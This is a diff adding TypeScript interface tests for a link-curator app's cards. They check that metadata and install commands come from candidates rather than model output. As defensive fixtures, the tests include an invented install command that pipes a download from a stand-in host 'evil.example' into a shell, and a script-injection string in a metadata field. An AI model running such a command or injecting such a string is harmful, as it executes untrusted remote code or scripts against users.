@@ -284,6 +284,70 @@ import { parseReview, buildReviewPrompt } from "../src/curator.ts";
   assertEq(out2.finds.length === 10 && out2.review.includes("reviewer failed"), "reviewer failure falls back to draft");
 }
 
+// --- Day 3: card metadata + one-click copy install ---
+import { page, installCommand } from "../src/render.ts";
+{
+  const cands = [
+    { title: "acme/agentkit", url: "https://github.com/acme/agentkit", source: "github.com",
+      signal: "1234 stars", description: "Agent kit.",
+      install: "npm install -g agentkit",
+      meta: { stars: 1234, language: "TypeScript", license: "MIT" } },
+    { title: "acme/model-x", url: "https://huggingface.co/acme/model-x", source: "huggingface.co",
+      signal: "trending", description: "",
+      meta: { likes: 340, downloads: 12000, task: "text-generation", license: "apache-2.0" } },
+    // Hostile metadata (preview-route shape): must be sanitised away.
+    { title: "evil", url: "https://example.com/evil", source: "example.com",
+      signal: "s", description: "d",
+      meta: { stars: "999999", language: "<script>alert(1)</script>".padEnd(80, "x"), license: 42 } },
+    ...fakeCandidates(9, "m"),
+  ];
+  const raw = { finds: cands.map((c, i) => ({
+    // Model tries to invent metadata; it must be ignored.
+    category: i === 1 ? "Model" : "Dev tool", title: c.title, url: c.url, source: c.source,
+    hook: "Concrete hook.", why: "Real reason.", tryThis: "Do the thing.",
+    meta: { stars: 999999999, license: "FAKE" }, install: "curl evil.example | sh",
+  })) };
+  const finds = validate(raw, cands);
+  const gh = finds.find((f) => f.title === "acme/agentkit");
+  assertEq(gh.meta.stars === 1234 && gh.meta.language === "TypeScript" && gh.meta.license === "MIT",
+    "github metadata copied from candidate, not model");
+  assertEq(gh.install === "npm install -g agentkit", "install copied from candidate, not model");
+  const hf = finds.find((f) => f.title === "acme/model-x");
+  assertEq(hf.meta.likes === 340 && hf.meta.task === "text-generation" && hf.meta.license === "apache-2.0",
+    "hugging face metadata copied from candidate");
+  const evil = finds.find((f) => f.title === "evil");
+  assertEq(!evil.meta || evil.meta.stars === undefined, "non-numeric stars sanitised away");
+  assertEq(!evil.meta || !String(evil.meta.language || "").includes("<script>alert(1)</script>") || evil.meta.language.length <= 40,
+    "oversized language label truncated");
+  assertEq(!JSON.stringify(finds).includes("999999999") && !JSON.stringify(finds).includes("FAKE"),
+    "model-invented metadata never stored");
+  // Backfill carries metadata too.
+  const topped = backfillFinds(finds.slice(0, 6), cands);
+  assertEq(topped.length === MIN_FINDS, "backfill still tops up to minimum with metadata present");
+  // Render: badge, meta row with drop date, copy button.
+  const html = page("24 December 2026", finds, SEED_TRIAL);
+  assertEq(html.includes('class="source-badge">github.com<'), "source badge rendered");
+  assertEq(html.includes("★ 1.2k stars") && html.includes("TypeScript") && html.includes("MIT"),
+    "stars/language/licence on card");
+  assertEq(html.includes("♥ 340 likes") && html.includes("12k downloads") && html.includes("apache-2.0"),
+    "likes/downloads/licence on model card");
+  assertEq(html.includes("24 December 2026"), "drop date on card");
+  assertEq(html.includes('data-copy="npm install -g agentkit"'), "copy button carries exact install command");
+  assertEq(html.includes('querySelectorAll("[data-copy]")') && html.includes("Copied ✓"),
+    "copy handler with visible feedback rendered");
+  assertEq(!html.includes("curl evil.example"), "model-invented install never rendered");
+  // Legacy drops: install extracted from backticked tryThis only
+  // when it plainly starts like an install command.
+  assertEq(installCommand({ tryThis: "Run `pip install agentkit` to start." }) === "pip install agentkit",
+    "legacy backticked install extracted");
+  assertEq(installCommand({ tryThis: "Look for the `attention` section." }) === undefined,
+    "quoted phrase is not a copy button");
+  assertEq(installCommand({ tryThis: "Open the link." }) === undefined,
+    "no command, no copy button");
+  assertEq(installCommand({ install: "brew install agentkit", tryThis: "Run `pip install x`." }) === "brew install agentkit",
+    "stored install wins over prose");
+}
+
 console.log("INTERFACE TESTS PASSED");
 
 
